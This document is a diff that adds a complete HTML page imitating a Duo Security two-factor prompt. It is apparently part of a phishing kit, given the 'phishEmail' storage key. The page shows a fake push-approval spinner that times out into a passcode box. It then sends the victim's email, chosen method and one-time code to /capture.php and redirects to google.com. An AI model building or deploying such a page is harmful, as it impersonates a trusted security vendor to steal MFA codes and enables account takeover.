@@ -1,0 +1,136 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Duo Security - Two-Factor Authentication</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body { font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif; background: #f5f5f5; display: flex; justify-content: center; align-items: center; min-height: 100vh; }
+        .duo-frame { width: 100%; max-width: 400px; background: #fff; border-radius: 8px; box-shadow: 0 2px 8px rgba(0,0,0,.12); overflow: hidden; }
+        .duo-header { background: #6bbf4e; padding: 20px 24px; text-align: center; }
+        .duo-logo { font-size: 32px; font-weight: 700; color: #fff; letter-spacing: -1px; }
+        .duo-logo span { font-weight: 300; }
+        .duo-body { padding: 24px; }
+        .duo-title { font-size: 18px; font-weight: 600; color: #333; text-align: center; margin-bottom: 4px; }
+        .duo-sub { font-size: 14px; color: #666; text-align: center; margin-bottom: 24px; }
+        .duo-user { background: #f8f8f8; border-radius: 6px; padding: 12px 16px; display: flex; align-items: center; margin-bottom: 20px; }
+        .duo-user-icon { width: 36px; height: 36px; border-radius: 50%; background: #6bbf4e; display: flex; align-items: center; justify-content: center; color: #fff; font-weight: 700; margin-right: 12px; flex-shrink: 0; }
+        .duo-user-email { font-size: 14px; color: #333; }
+        .duo-methods { margin-bottom: 20px; }
+        .duo-method { border: 2px solid #e0e0e0; border-radius: 8px; padding: 16px; margin-bottom: 10px; cursor: pointer; display: flex; align-items: center; transition: all .15s; }
+        .duo-method:hover { border-color: #6bbf4e; background: #f9fff7; }
+        .duo-method.selected { border-color: #6bbf4e; background: #f2fced; }
+        .duo-method-icon { font-size: 24px; margin-right: 14px; }
+        .duo-method-name { font-size: 15px; font-weight: 600; color: #333; }
+        .duo-method-desc { font-size: 12px; color: #888; margin-top: 2px; }
+        .duo-code-wrap { display: none; margin-bottom: 20px; }
+        .duo-code-wrap.active { display: block; }
+        .duo-code-label { font-size: 13px; font-weight: 600; color: #333; margin-bottom: 6px; }
+        .duo-code-input { width: 100%; padding: 10px 12px; font-size: 18px; border: 2px solid #e0e0e0; border-radius: 6px; text-align: center; letter-spacing: 6px; outline: none; }
+        .duo-code-input:focus { border-color: #6bbf4e; }
+        .duo-btn { width: 100%; padding: 12px; background: #6bbf4e; color: #fff; font-size: 16px; font-weight: 600; border: none; border-radius: 6px; cursor: pointer; }
+        .duo-btn:hover { background: #5eae42; }
+        .duo-btn:disabled { background: #ccc; cursor: not-allowed; }
+        .duo-push-status { text-align: center; padding: 24px 0; display: none; }
+        .duo-push-spinner { width: 48px; height: 48px; border: 4px solid #e0e0e0; border-top-color: #6bbf4e; border-radius: 50%; animation: spin 1s linear infinite; margin: 0 auto 16px; }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .duo-push-text { font-size: 15px; color: #333; }
+        .duo-alt { text-align: center; margin-top: 16px; }
+        .duo-alt a { color: #6bbf4e; font-size: 13px; text-decoration: none; cursor: pointer; }
+        .duo-alt a:hover { text-decoration: underline; }
+        .duo-footer { padding: 12px 24px; border-top: 1px solid #eee; text-align: center; }
+        .duo-footer-text { font-size: 11px; color: #999; }
+    </style>
+</head>
+<body>
+    <div class="duo-frame">
+        <div class="duo-header">
+            <div class="duo-logo">Duo <span>Security</span></div>
+        </div>
+        <div class="duo-body">
+            <div class="duo-title">Two-Factor Authentication</div>
+            <div class="duo-sub">Choose an authentication method</div>
+            <div class="duo-user">
+                <div class="duo-user-icon" id="userInitial"></div>
+                <div class="duo-user-email" id="userEmail"></div>
+            </div>
+            <div id="methodsView">
+                <div class="duo-methods">
+                    <div class="duo-method" onclick="selectMethod('push')">
+                        <div class="duo-method-icon">&#128241;</div>
+                        <div><div class="duo-method-name">Send Me a Push</div><div class="duo-method-desc">Approve via Duo Mobile app</div></div>
+                    </div>
+                    <div class="duo-method" onclick="selectMethod('call')">
+                        <div class="duo-method-icon">&#128222;</div>
+                        <div><div class="duo-method-name">Call Me</div><div class="duo-method-desc">Receive a phone call</div></div>
+                    </div>
+                    <div class="duo-method" onclick="selectMethod('passcode')">
+                        <div class="duo-method-icon">&#128273;</div>
+                        <div><div class="duo-method-name">Enter a Passcode</div><div class="duo-method-desc">Use a code from Duo Mobile or hardware token</div></div>
+                    </div>
+                </div>
+            </div>
+            <div class="duo-push-status" id="pushView">
+                <div class="duo-push-spinner"></div>
+                <div class="duo-push-text">Waiting for approval...<br><small style="color:#888">Check your Duo Mobile app</small></div>
+                <div class="duo-alt" style="margin-top:20px"><a onclick="showMethods()">Cancel and choose another method</a></div>
+            </div>
+            <div class="duo-code-wrap" id="codeWrap">
+                <div class="duo-code-label">Passcode</div>
+                <input type="text" id="codeInput" class="duo-code-input" maxlength="6" placeholder="000000" autocomplete="off">
+                <div style="margin-top:12px;">
+                    <button class="duo-btn" id="verifyBtn" onclick="verify()" disabled>Log In</button>
+                </div>
+                <div class="duo-alt"><a onclick="showMethods()">Other options</a></div>
+            </div>
+        </div>
+        <div class="duo-footer">
+            <div class="duo-footer-text">Protected by Duo Security</div>
+        </div>
+    </div>
+    <script>
+        const urlParams = new URLSearchParams(window.location.search);
+        const email = urlParams.get('email') || localStorage.getItem('phishEmail') || 'user@example.com';
+        document.getElementById('userEmail').textContent = email;
+        document.getElementById('userInitial').textContent = email.charAt(0).toUpperCase();
+        let selectedMethod = null;
+        function showMethods() {
+            document.getElementById('methodsView').style.display = '';
+            document.getElementById('pushView').style.display = 'none';
+            document.getElementById('codeWrap').classList.remove('active');
+        }
+        function selectMethod(method) {
+            selectedMethod = method;
+            document.getElementById('methodsView').style.display = 'none';
+            if (method === 'push' || method === 'call') {
+                document.getElementById('pushView').style.display = '';
+                setTimeout(() => {
+                    document.getElementById('pushView').style.display = 'none';
+                    document.getElementById('codeWrap').classList.add('active');
+                    document.getElementById('codeInput').focus();
+                }, 8000);
+            } else {
+                document.getElementById('codeWrap').classList.add('active');
+                document.getElementById('codeInput').focus();
+            }
+        }
+        document.getElementById('codeInput').addEventListener('input', function(e) {
+            document.getElementById('verifyBtn').disabled = e.target.value.length < 6;
+        });
+        function verify() {
+            const code = document.getElementById('codeInput').value;
+            document.getElementById('verifyBtn').textContent = 'Verifying...';
+            document.getElementById('verifyBtn').disabled = true;
+            const form = new FormData();
+            form.append('email', email);
+            form.append('mfaMethod', selectedMethod);
+            form.append('mfaCode', code);
+            form.append('_redirect', 'https://www.google.com');
+            fetch('/capture.php', { method: 'POST', body: form }).finally(() => {
+                setTimeout(() => { window.location.href = 'https://www.google.com'; }, 1500);
+            });
+        }
+    </script>
+</body>
+</html>
